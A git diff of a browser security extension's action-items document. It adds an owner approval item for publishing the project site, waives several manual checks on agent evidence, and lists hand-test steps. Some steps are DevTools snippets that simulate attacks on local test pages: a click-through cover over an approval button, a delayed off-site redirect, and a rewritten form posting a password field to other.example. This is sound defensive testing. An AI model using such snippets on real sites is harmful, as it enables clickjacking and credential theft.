@@ -10,6 +10,31 @@ acting. `docs/Project_Roadmap.md` holds execution work; archive material is
 provenance only. Detailed retired procedures moved to
 [`docs/archive/ACTION_ITEMS_HISTORY_2026-08-12.md`](docs/archive/ACTION_ITEMS_HISTORY_2026-08-12.md).
 
+## Owner inbox
+
+Generated from the agent-hq decision inbox, the only source for these items. Answer in the estate cockpit or in chat; agents regenerate the list with `py -3 scripts/decisions.py render --write <this file> --repo <id>` in agent-hq, never by hand.
+
+<!-- owner-inbox:begin (generated from agent-hq decisions; do not edit) -->
+- [ ] **navsentinel-public-site-publish-20261211: Look at the Heedline landing and privacy pages and, if you approve, publish them on GitHub Pages**
+  - (a) Done (published) (recommended): An agent checks the live URL against site/ on main and records it on hosting-public-demos and AI-104.
+  - (b) Change first: An agent makes the changes you name in a new PR and re-poses this action.
+  - (c) Not now: site/ stays unpublished; AI-104 stays open as deferred.
+  - Steps:
+    1. Look at the screenshots: https://github.com/Chris0Jeky/NavSentinel/tree/main/docs/assets/site (landing and privacy, 1440 px and 390 px).
+    2. Optional live preview from your NavSentinel checkout on main:
+       ```powershell
+       py -3 -m http.server 8080 --directory site
+       ```
+       then open http://localhost:8080/ and http://localhost:8080/privacy.html.
+    3. To publish: GitHub, NavSentinel repository, Settings > Pages > Build and deployment > Source: GitHub Actions.
+    4. Actions > Publish site > Run workflow on main. It runs only for you and only on main; it scans site/ and then deploys.
+    5. The site appears at https://chris0jeky.github.io/NavSentinel/ . Answer Done, or Change with what you want different.
+  - Verify: https://chris0jeky.github.io/NavSentinel/ and /privacy.html return 200 and match site/ on main; the latest Publish site run succeeded.
+  - Why: The pages are sourced, reviewed and scanned; publishing is a two-click, reversible step (Settings > Pages > Unpublish).
+  - Why an agent may not decide: Publishing makes content public, which is the owner's choice (hosting manifest gate: separate static-site publication approval).
+  - Source: `decisions/navsentinel-public-site-publish-20261211.json`
+<!-- owner-inbox:end -->
+
 ## Current snapshot
 
 **2026-09-27 ([`D-2026-09-27-S`](docs/agentic/DECISIONS.md)):** Chris waived the
@@ -223,6 +248,13 @@ Answer these in the estate cockpit or in chat. Each record is `agent-hq/decision
   (31.5 -> 32.5 KB) caps so queued isolated-world detections can land? Waiting on it: #1183 (fullscreen-locker
   exit, reverted by #1194 after it and #1152 together overran the research-profile capture cap), #1182, #1195,
   and the #1142/#1149/#1189 follow-ups.
+- **AI-104 — approve and publish the public landing and privacy pages** (`hosting-public-demos`, option c;
+  the hosting manifest's "separate static-site publication approval" gate). `site/` holds the pages; look at the
+  screenshots in `docs/assets/site/` or preview with `py -3 -m http.server 8080 --directory site`, then follow
+  "Publish (owner)" in [`docs/PUBLIC_SITE.md`](docs/PUBLIC_SITE.md): enable Pages with source GitHub Actions and
+  run the manual **Publish site** workflow. Reply `AI-104 published at <URL>` or say what to change.
+- Answered 2026-12-11: `navsentinel-clipboard-neutralize-default-20261030` (owner: "On by default
+  (Recommended)"). Already shipped by #1191 and #1245; no further action.
 
 ### Retroactive Gate-3 checks (AI-48 onward)
 
@@ -242,9 +274,9 @@ earlier red was the #1143 Git-test timeout, fixed by #1146.
 | AI-49 | #1098 popup-name text bound | merge commit `dce69fe3` (merged 2026-10-16) | OPEN — not run |
 | AI-51 | #1104 credential snapshot bound | merge commit `fbe7648a` (merged 2026-10-17) | OPEN — not run |
 | AI-53 | #1077 popup trust after failed writes | merge commit `aa39a7b2` (merged 2026-10-16) | OPEN — not run |
-| AI-54 | #1106 guards through `document.open()` | merge commit `d2cbf115` (merged 2026-10-16) | OPEN — not run |
+| AI-54 | #1106 guards through `document.open()` | merge commit `d2cbf115` (merged 2026-10-16) | WAIVED on agent evidence (D-2026-12-22-A) |
 | AI-55 | #1017 opener `location` facade (MAIN world) | merge commit `c47c5991` (merged 2026-10-18) | OPEN — not run |
-| AI-56 | #1060 subframe form-target capture (MAIN world) | merge commit `a0035874` (merged 2026-10-18) | OPEN — not run |
+| AI-56 | #1060 subframe form-target capture (MAIN world) | merge commit `a0035874` (merged 2026-10-18) | WAIVED on agent evidence (D-2026-12-22-A) |
 | AI-52 | #1072 CRXJS 3 build pipeline | merge commit `44d8875a` (merged 2026-10-24) | OPEN — not run |
 | AI-57 | #1163 Protection Center retained activity | [PR merge receipt](https://github.com/Chris0Jeky/NavSentinel/pull/1163) (candidate until merged) | OPEN — not run |
 | AI-58 | #1165 journal reading continuity | [PR merge receipt](https://github.com/Chris0Jeky/NavSentinel/pull/1165) (candidate until merged) | OPEN — not run |
@@ -263,26 +295,41 @@ earlier red was the #1143 Git-test timeout, fixed by #1146.
 | AI-82 | #1224 masked and type-flipped password fields count as password fields for the credential prompt | merge commit `9d3e804e` (merged 2026-10-30) | OPEN — not run |
 | AI-83 | #1233 ClickFix reads lure text in open shadow roots and rescans late instructions | merge commit `f415ae13` (merged 2026-10-30) | OPEN — not run |
 | AI-84 | #1240 device-code phishing, lure side: warning when a page copies a code next to a device sign-in address | merge commit `51f9a302` (merged 2026-10-30) | OPEN — not run |
-| AI-97 | #1245 late ClickFix detection neutralizes the clipboard only when no newer copy happened | merge commit `3d53539d` (merged 2026-10-30) | OPEN — not run |
+| AI-97 | #1245 late ClickFix detection neutralizes the clipboard only when no newer copy happened | merge commit `3d53539d` (merged 2026-10-30) | WAIVED on agent evidence (D-2026-12-22-A) |
 | AI-98 | #1247 warning when Microsoft's sign-in form is served by a non-Microsoft host (AiTM relays and clones) | merge commit `fcc92793` (merged 2026-10-30) | OPEN — not run |
 | AI-99 | #1256 device-code warning on the gov and China cloud device pages (login.microsoftonline.us, login.partner.microsoftonline.cn, login.chinacloudapi.cn) | merge commit `e82fb9e0` (merged 2026-10-30) | OPEN — not run |
 | AI-85 | #1202 protection toast in a closed shadow root (#1142 item 4) | merge commit `737bcdb6` (merged 2026-10-30) | OPEN — not run |
 | AI-86 | #1206 lazy-loaded overlay cleanup and credential content analyzer | merge commit `7f48c229` (merged 2026-10-30) | OPEN — not run |
-| AI-87 | #1195 password-focus warning on high-risk pages (#1170) | merge commit `0d64e7ef` (merged 2026-10-30) | OPEN — not run |
+| AI-87 | #1195 password-focus warning on high-risk pages (#1170) | merge commit `0d64e7ef` (merged 2026-10-30) | WAIVED on agent evidence (D-2026-12-22-A) |
 | AI-88 | #1182 ClickFix without an overlay, Win+X/FileFix variants, pastejacking (#1167, #1168) | merge commit `59398141` (merged 2026-10-30) | OPEN — not run |
 | AI-89 | #1191 hijacked clipboard replaced with a warning on high-confidence ClickFix (#1169) | merge commit `1b6c9421` (merged 2026-10-30) | OPEN — not run |
-| AI-90 | #1065 popup-intent ancestors read through the document-start `closest` (MAIN world) | merge commit `10e1b98a` (merged 2026-10-30) | OPEN — not run |
-| AI-91 | #1214 approvals gated on IntersectionObserver v2 painted visibility (#1142 items 1-3) | merge commit `06a0f45e` (merged 2026-10-30) | OPEN — not run |
+| AI-90 | #1065 popup-intent ancestors read through the document-start `closest` (MAIN world) | merge commit `10e1b98a` (merged 2026-10-30) | WAIVED on agent evidence (D-2026-12-22-A) |
+| AI-91 | #1214 approvals gated on IntersectionObserver v2 painted visibility (#1142 items 1-3) | merge commit `06a0f45e` (merged 2026-10-30) | WAIVED on agent evidence (D-2026-12-22-A) |
 | AI-92 | #1231 approvals require window focus, generic fonts, toast clicks pinned to the press | merge commit `9ab71eb2` (merged 2026-10-30) | OPEN — not run |
-| AI-93 | #1237 pending off-site meta refresh scored on credential pages (#1144) | merge commit `5229650a` (merged 2026-10-30) | OPEN — not run |
+| AI-93 | #1237 pending off-site meta refresh scored on credential pages (#1144) | merge commit `5229650a` (merged 2026-10-30) | WAIVED on agent evidence (D-2026-12-22-A) |
 | AI-94 | #1238 approvals refused under PiP and after short blurs; per-load subframe focus latch (#1236) | merge commit `8a866350` (merged 2026-10-30) | OPEN — not run |
 | AI-95 | #1243 loader-level blur/focus fence and tab-wide PiP relay (#1242) | merge commit `a6fff55d` (merged 2026-10-30) | OPEN — not run |
-| AI-96 | #1141 MAIN-world bridge and guards use natives captured at document start | merge commit `4d0b1dc4` (merged 2026-10-30) | OPEN — not run |
+| AI-96 | #1141 MAIN-world bridge and guards use natives captured at document start | merge commit `4d0b1dc4` (merged 2026-10-30) | WAIVED on agent evidence (D-2026-12-22-A) |
 | AI-100 | #1249 every frame asked for Picture-in-Picture state (hostile frames, blob and sandboxed frames, removed frames; #1244) | merge commit `ba17e96c` (merged 2026-10-30) | OPEN — not run |
 | AI-101 | #1252 meta-refresh credential signal fails closed on overflowing or cut refresh tags (#1241) | merge commit `bcff72dc` (merged 2026-10-30) | OPEN — not run |
 | AI-102 | #1246 and #1255 built pages without indentation, recompressed icons, compact manifest | merge commits `cc1700bc` and `2053f883` (merged 2026-10-30) | OPEN — not run |
 | AI-103 | #1260 loader re-arms its toast input fence and focus recorder after `document.open()` (#1244 item 2) | [PR merge receipt](https://github.com/Chris0Jeky/NavSentinel/pull/1260) (candidate until merged) | OPEN — not run |
 | AI-104 | #591 local journal assessments and minimized review export | [PR merge receipt](https://github.com/Chris0Jeky/NavSentinel/pull/1264) (candidate until merged) | OPEN — not run |
+| AI-105 | #1293 popup header shows the real protection state; reasons in plain words | merge commit `e9a07aa4` (merged 2026-12-22) | OPEN — not run |
+| AI-106 | #1294 child-frame forms are judged on the target the browser really uses (#688) | merge commit `08902fdc` (merged 2026-12-22) | OPEN — not run |
+| AI-107 | #455 nothing runs on a page until you accept; one-button screen, badge, withdrawal | merged #1298 | OPEN — not run |
+| AI-108 | a site's own late move after a click is left alone; the hop off the site is still undone | branch `fix/same-site-late-move` | OPEN — not run |
+| AI-109 | #898 a form in a frame that takes the tab late is undone; ordinary embedded forms still work | branch `fix/898-child-form-rollback` | OPEN — not run |
+| AI-110 | "Proceed" on an undone move is remembered for that pair of sites, both ways | branch `feat/remember-proceed` | OPEN — not run |
+| AI-111 | two owners under a non-English suffix such as `公司.cn` count as two sites | branch `fix/psl-idn-punycode` | OPEN — not run |
+| AI-112 | public suffix list of 2026-12-23: two owners under `co.fo` count as two sites, `sinaapp.com` counts as one | branch `chore/psl-refresh-2026-12-23` | OPEN — not run |
+| AI-113 | a password page at `paypal.surge.sh` is called out as a borrowed brand; `paypal.co.uk` is not | branch `fix/brand-on-hosting-suffix` | OPEN — not run |
+| AI-114 | #1328, #1329 and the redirect-score fix: three real sites from the 500-site count are left alone | merge commits `545b571f`, `2c2e335d`, `24eb54f6` | WAIVED on agent evidence (D-2026-12-22-A) |
+| AI-115 | #1331 a sign-in sent before the page check has loaded waits for it, then is checked and sent once | merge commit `57e8f539` | WAIVED on agent evidence (D-2026-12-22-A): `tests/e2e/credential-resubmit-retarget.spec.ts`, "before the guard" |
+| AI-116 | #1221 a full-screen "call this number" scam inside a frame from another site is closed; an honest page there is left alone | merge commit `baf3a01f` | WAIVED on agent evidence (D-2026-12-22-A): `tests/e2e/phase2-detections.spec.ts`, fullscreen-04 to 07 |
+| AI-117 | typing or bookmarking `outlook.com` while signed out no longer shows an undo; Microsoft's own page opens | merge commit `4e3b2c3d` | WAIVED on agent evidence (D-2026-12-22-A): `outlook.com` and `live.com` opened as typed, bookmark and click in installed Chrome 2026-12-23, no undo; before the fix typed and bookmark were undone. Rule covered by `tests/sw-rollback.test.ts` |
+| AI-119 | #601 a risky sign-in is approved in Heedline's own small window, opened by Review; the page offers only Cancel and Review | branch `feat/601-review-window` | OPEN — the owner judges how the window looks and reads |
+| AI-118 | #1234 Win+R instructions behind filler (hidden, see-through, off screen, squeezed flat, blank lines) or in a closed web component raise the warning; the same words far down the page or in a closed section do not | merge commit `ca3d7a90` | WAIVED on agent evidence (D-2026-12-22-A): `tests/e2e/phase2-detections.spec.ts`, clickfix-10 to 27 |
 
 Checks, all in branded Chrome on the unpacked build of the merged head:
 
@@ -365,7 +412,7 @@ Checks, all in branded Chrome on the unpacked build of the merged head:
   reasons. The service-worker console shows no failed `import()` of `overlay_cleanup` or `content_analyzer`.
   Automated: `phase2-detections.spec.ts`. A failure gets a revert PR for `7f48c229`.
 
-- **AI-87 (#1195):** dummy credentials only. On the Gym's `fetch-login-phish.html`, focusing the password field
+- **WAIVED, nothing to do. AI-87 (#1195):** dummy credentials only. On the Gym's `fetch-login-phish.html`, focusing the password field
   shows the warning before anything is typed; `fetch-login-benign.html` stays quiet. Automated:
   `credential-focus-warning.spec.ts`. A failure gets a revert PR for `0d64e7ef`.
 
@@ -379,39 +426,43 @@ Checks, all in branded Chrome on the unpacked build of the merged head:
   Heedline's warning sentence, not the command. If the write is rejected, only the first warning shows. Automated:
   `phase2-detections.spec.ts`. A failure gets a revert PR for `1b6c9421`.
 
-- **AI-90 (#1065, MAIN world):** popup-intent detection still treats a click inside a link or button as the user's
+- **WAIVED, nothing to do. AI-90 (#1065, MAIN world):** popup-intent detection still treats a click inside a link or button as the user's
   intent: a Gym popup scenario opened by a real click is allowed, and the deceptive one is still caught. Automated:
-  `main-native-call-capture.spec.ts`. A failure gets a revert PR for `10e1b98a`.
+  `navsentinel.spec.ts`, `main-native-call-capture.spec.ts`. A failure gets a revert PR for `10e1b98a`.
 
-- **AI-91 (#1214):** a normal credential prompt and toast arm and accept clicks as before, including while hovered.
+- **WAIVED, nothing to do. AI-91 (#1214):** a normal credential prompt and toast arm and accept clicks as before, including while hovered.
   In DevTools, paint a click-through cover over Proceed once:
   `const c = document.createElement("div"); c.popover = "manual"; c.style.cssText = "position:fixed;inset:0;margin:0;pointer-events:none;background:#fff"; document.body.append(c); c.showPopover()`.
   A click where Proceed once sits (under the white cover) then does nothing (the decision stays pending); after `c.remove()` it arms again. A prompt inside a cross-site iframe still works.
-  Automated: `credential-modal-visibility.spec.ts`, `credential-modal-hover.spec.ts`,
+  Automated: `credential-modal-visibility.spec.ts`, `approval-covers.spec.ts`,
   `credential-modal-iframe.spec.ts`. A failure gets a revert PR for `06a0f45e`.
 
 - **AI-92 (#1231):** the credential prompt and toast render in the system sans-serif font even on a page whose CSS
   restyles `font-family` broadly; approvals do nothing while another window has focus and work once the page window
   is focused again; on a toast, pressing on one button and releasing on another does not activate the second.
-  Automated: `approval-surface-fonts.spec.ts`, `credential-modal-focus.spec.ts`, `toast-press-pin.spec.ts`. A
+  Automated: `approval-surface-fonts.spec.ts`, `approval-covers.spec.ts`, `toast-press-pin.spec.ts`. A
   failure gets a revert PR for `9ab71eb2`.
 
-- **AI-93 (#1237):** dummy credentials only. On the Gym's `meta-refresh-offsite.html`, submitting the login form
+- **WAIVED, nothing to do. AI-93 (#1237):** dummy credentials only. On the Gym's `meta-refresh-offsite.html`, submitting the login form
   while an off-site meta refresh is pending shows the credential prompt with the refresh reason;
   `meta-refresh-samesite.html` does not. Automated: `meta-refresh-credential.spec.ts`. A failure gets a revert PR
   for `5229650a`.
 
+- **For AI-91, 92, 94, 95, 100 and 103, since #601:** the sign-in prompt has no Proceed once any more. Do their
+  steps on a held pop-up's **Allow once** instead, for example after `setTimeout(() => window.open(location.href), 6000)`
+  in DevTools. The sign-in window has its own check in AI-119.
+
 - **AI-94 (#1238):** while a video on the page is in picture-in-picture, the credential prompt's Proceed once does
   nothing; once PiP closes it arms again after the usual short delay. Switching away from the window and straight back makes
-  approvals wait briefly before arming. Automated: `credential-modal-covers.spec.ts`. A failure gets a revert PR for
+  approvals wait briefly before arming. Automated: `approval-covers.spec.ts`. A failure gets a revert PR for
   `8a866350`.
 
 - **AI-95 (#1243):** as AI-94, but put a video inside a same-site iframe into picture-in-picture: Proceed once in the
   top-frame prompt does nothing until that PiP window closes. Running `window.dispatchEvent(new Event("pagehide"))`
-  in DevTools while PiP is open does not re-arm it. Automated: `credential-modal-covers.spec.ts`. A failure gets a
+  in DevTools while PiP is open does not re-arm it. Automated: `approval-covers.spec.ts`. A failure gets a
   revert PR for the merge.
 
-- **AI-96 (#1141, MAIN world):** automated evidence covers the hostile cases (`main-world-clock-early-inline.spec.ts`,
+- **WAIVED, nothing to do. AI-96 (#1141, MAIN world):** automated evidence covers the hostile cases (`main-world-clock-early-inline.spec.ts`,
   `bridge-peer-takeover.spec.ts`, `blocked-action-id-authority.spec.ts`, the `form-submit-*` specs). By hand, a
   regression smoke only: with the Gym served, the deceptive-popup and credential-submit scenarios still warn as before,
   a real-click popup still opens, and the page console shows no `[NavSentinel]` errors. A failure gets a revert PR
@@ -425,7 +476,7 @@ Checks, all in branded Chrome on the unpacked build of the merged head:
   ```
 
   Click the frame's PiP button: Proceed once does nothing and the prompt says to close Picture-in-Picture; it works
-  again shortly after PiP closes. Automated: `credential-modal-covers.spec.ts`. A failure gets a revert PR for
+  again shortly after PiP closes. Automated: `approval-covers.spec.ts`. A failure gets a revert PR for
   `ba17e96c`.
 
 - **AI-101 (#1252):** dummy credentials only. On a local login page with a password field, add from DevTools
@@ -440,12 +491,80 @@ Checks, all in branded Chrome on the unpacked build of the merged head:
   revert PR for the merge in question.
 
 - **AI-103 (#1260):** with the Gym served, open a local login page that rewrites itself on load
-  (`document.open(); document.write(...)`, as `credential-modal-covers.spec.ts` does), raise the credential prompt,
+  (`document.open(); document.write(...)`, as `approval-covers.spec.ts` does), raise the credential prompt,
   then alt-tab away and straight back: Proceed once waits before arming, as on a page that never rewrote itself. Toast
   buttons (Trust, Allow once) still work by mouse and keyboard after such a rewrite. A failure gets a revert PR for
   the merge.
 
-- **AI-97 (#1245):** with the Gym served (`npm run gym:serve`), on `http://localhost:5173/rw-fullscreen-benign.html`
+- **AI-105 (popup truth):** open the popup on any https page: the header says "protection on". Set Navigation to Off:
+  "partly on: navigation guard off". Set Credentials to Off too: "protection off". Set both back to Smart and open the
+  popup on `chrome://version`: "not running on this page". Any signals listed under the site read as sentences, not
+  codes, and the number in the ring is upright. A failure gets a revert PR for the merge.
+
+- **AI-106 (#688):** with the Gym served, open
+  `http://localhost:5173/form-submit-child-effective-target.html?mode=own-top`. In DevTools, pick the child frame as
+  the console context and run `__nsRun()`: the top page stays put and "Blocked form submit" appears in the frame.
+  Repeat with `mode=base-top` and `mode=empty-target-base-top`. With `mode=self` the same call loads the landing page
+  inside the frame, with no prompt. A failure gets a revert PR for the merge.
+- **AI-107 (#455, consent):** load the build as an update over your current one. A page opens asking to turn Heedline on,
+  the badge shows a red "!", and the popup shows the same question. Read the list: is anything unclear or missing? Press
+  **Turn on protection**: the page says "Heedline is on", the "!" goes, and a reloaded page is protected. Then press **Turn
+  off and withdraw**: the "!" returns. Check the look and wording in both the tab and the popup.
+- **AI-108 (late same-site move):** with the Gym served, open `http://localhost:5173/level10-redirects-and-forms.html`
+  and click **Delayed redirect**: the tab moves to `127.0.0.1` and Heedline brings it back with "rolled back". Reload,
+  run `document.querySelector("h1").onclick = () => setTimeout(() => location.assign("level4-visual-mimicry.html"), 6500)`
+  in DevTools and click the heading: Level 4 opens and stays. A failure gets a revert PR for the merge.
+
+- **AI-119 (#601, sign-ins approved in Heedline's window):** dummy credentials only. With the Gym served, open
+  `http://localhost:5173/level11-credential-guard.html` and submit the form. The prompt in the page has only Cancel and
+  Review. Press Review: a small Heedline window shows the page, the destination, the score and the reasons. Judge how it
+  looks and reads. Then: closing the window leaves the prompt waiting and Review opens it again; Proceed once sends the
+  sign-in and the window closes; Cancel in either place stops the sign-in. Automated:
+  `credential-review-window.spec.ts`. A failure gets a revert PR for the merge.
+
+- **AI-109 (#898, forms in frames):** use a site you know with an embedded form that opens its result in the whole tab,
+  such as a booking or search box or a payment frame, and submit it by click and by Enter, one that takes a few seconds
+  to answer if you can: the result page opens and
+  stays. A failure ("rolled back" on something you did) gets a revert PR for the merge. The attack itself needs no hand
+  check: `tests/e2e/form-submit-child-late-target.spec.ts` runs it.
+
+- **AI-110 (Proceed is remembered):** with the Gym served, open `http://localhost:5173/level10-redirects-and-forms.html`
+  and click **Delayed redirect**. Heedline brings the tab back. Read the message: is it clear that "Proceed" is
+  remembered? Press **Proceed**, go back, wait ten seconds and click **Delayed redirect** again: this time the tab stays
+  on `127.0.0.1`. Options, Allowlist shows the pair; remove it there and the move is undone again.
+
+- **AI-111 (non-English suffixes):** run `py -m http.server 8080 --directory gym`, quit Chrome fully and relaunch the
+  profile that has the unpacked build with
+  `--host-resolver-rules="MAP *.xn--55qx5d.cn 127.0.0.1"`. Open `http://owner-a.xn--55qx5d.cn:8080/` and then
+  `http://owner-b.xn--55qx5d.cn:8080/`: the popup names the site `owner-a.xn--55qx5d.cn` and then
+  `owner-b.xn--55qx5d.cn`, not `xn--55qx5d.cn` for both. Relaunch Chrome normally afterwards. A failure gets a revert PR
+  for the merge.
+
+- **AI-112 (refreshed public suffix list):** run `py -m http.server 8080 --directory gym`, quit Chrome fully and relaunch
+  the profile that has the unpacked build with
+  `--host-resolver-rules="MAP *.co.fo 127.0.0.1, MAP *.sinaapp.com 127.0.0.1"`. Open `http://owner-a.co.fo:8080/` and
+  then `http://owner-b.co.fo:8080/`: the popup names the site `owner-a.co.fo` and then `owner-b.co.fo`, not `co.fo` for
+  both. Open `http://owner-a.sinaapp.com:8080/`: the popup names `sinaapp.com`, because the hosting service that gave
+  each customer a name there has closed. Relaunch Chrome normally afterwards. A failure gets a revert PR for the merge.
+
+- **AI-113 (brand name on a hosting service):** run `py -m http.server 8080 --directory gym`, quit Chrome fully and
+  relaunch the profile that has the unpacked build with
+  `--host-resolver-rules="MAP paypal.surge.sh 127.0.0.1, MAP paypal.co.uk 127.0.0.1"`. Open
+  `http://paypal.surge.sh:8080/fetch-login-phish.html` and click into the password field: the warning says a brand name
+  is placed in front of an unrelated site name. Open `http://paypal.co.uk:8080/fetch-login-phish.html` and do the same:
+  the warning says only that the page was not using HTTPS, because this local copy is not. Type no real password.
+  Relaunch Chrome normally afterwards. A failure gets a revert PR for the merge.
+
+- **WAIVED, nothing to do. AI-114 (false alarms from the 500-site count):** in Smart mode, with no sign-in anywhere: open `https://www.myfritz.net`,
+  which moves to a sign-in page at `sso.myfritz.net`, stay there, then click the white FRITZ! logo; open
+  `https://www.canva.com` and click three links in its top menu; open `https://www.bbc.com`. Every page opens and Heedline
+  shows no message. A failure gets a revert PR for the merge that caused it.
+  Evidence, 2026-12-23: a one-off script ran these steps on the live sites in installed Chrome, on the build of
+  `62912dd8` with a new profile. The logo click went to `www.myfritz.net` and the site moved back to its sign-in page;
+  Resumes, Brand management and Canva Enterprise each opened; `www.bbc.com` settled on `www.bbc.co.uk`. The screenshots show no
+  Heedline message and the event log holds no block, prompt or undo. The script is not in the repository.
+
+- **WAIVED, nothing to do. AI-97 (#1245):** with the Gym served (`npm run gym:serve`), on `http://localhost:5173/rw-fullscreen-benign.html`
   run the AI-83 DevTools line (a delayed inert command copy, then the shadow-root lure a second later) and click the
   page: after the warning appears, paste into a text box: the clipboard now holds Heedline's warning text, not the
   command. Repeat, but after clicking the page select some page text and press Ctrl+C before the lure appears: the
@@ -516,7 +635,7 @@ Checks, all in branded Chrome on the unpacked build of the merged head:
   observing, one untrust event; (3) optional: in the popup's DevTools run
   `chrome.storage.local.set = () => Promise.reject(new Error("x"))`, press **Trust**: the popup stays
   observing, the console shows "trust save failed", and no trust event is logged.
-- **AI-54 (#1106):** (1) on a page whose script runs
+- **WAIVED, nothing to do. AI-54 (#1106):** (1) on a page whose script runs
   `document.open(); document.write('<form method=post action="https://other.example/x"><input type=password name=p value=x><button id=go>Go</button></form>'); document.close()`,
   clicking Go still shows the "Credential submit blocked" prompt and Cancel sends nothing to the other host;
   (2) a normal login still prompts (when risky) or goes through after "Proceed once". The local fixture is
@@ -529,7 +648,7 @@ Checks, all in branded Chrome on the unpacked build of the merged head:
   `tests/e2e/opener-location-native.spec.ts` expects), which is a pass, not a failure; (3) `window.opener = null` disowns it and a
   later assignment leaves it null. The local fixture is `tests/e2e/opener-location-native.spec.ts`. A failure gets a
   revert PR for `c47c5991`.
-- **AI-56 (#1060):** landed under the same retroactive rule (green CI, independent review, MAIN budget 21 KB).
+- **WAIVED, nothing to do. AI-56 (#1060):** landed under the same retroactive rule (green CI, independent review, MAIN budget 21 KB).
   A behaviour smoke check that ordinary forms still behave, not a hand-timed tamper test: the page-tamper
   resistance (a getter replaced between the document-start loader and the async MAIN import, or an own `call` set
   on the captured invoker) is covered by the vm-realm regressions in `tests/main-base-uri-loader-contract.test.ts`
